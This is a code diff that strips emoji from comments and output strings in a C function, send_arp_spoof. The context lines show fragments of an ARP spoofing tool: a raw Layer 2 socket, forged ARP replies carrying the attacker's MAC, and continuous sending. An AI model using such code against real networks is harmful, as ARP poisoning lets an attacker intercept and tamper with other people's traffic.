@@ -35,7 +35,7 @@ void send_arp_spoof(const char *iface,
                     const char *target_ip,
                     const char *spoof_ip) {
 
-    // raw socket — Layer 2 access 👑
+    // raw socket — Layer 2 access 
     int sock = socket(AF_PACKET, 
                       SOCK_RAW, 
                       htons(ETH_P_ARP));
@@ -72,7 +72,7 @@ void send_arp_spoof(const char *iface,
     arp->arp_pro = htons(ETH_P_IP);     // IPv4
     arp->arp_hln = 6;                   // MAC size
     arp->arp_pln = 4;                   // IP size
-    arp->arp_op  = htons(ARPOP_REPLY);  // Reply 😈
+    arp->arp_op  = htons(ARPOP_REPLY);  // Reply 
 
     // sender MAC = attacker MAC
     memcpy(arp->arp_sha, attacker_mac, 6);
@@ -97,7 +97,7 @@ void send_arp_spoof(const char *iface,
     memset(addr.sll_addr, 0xff, 6);
 
     // send continuously
-    printf("🔴 ARP Spoofing started\n");
+    printf(" ARP Spoofing started\n");
     printf("   Target : %s\n", target_ip);
     printf("   Spoofing: %s\n", spoof_ip);
     printf("   As MAC  : ");
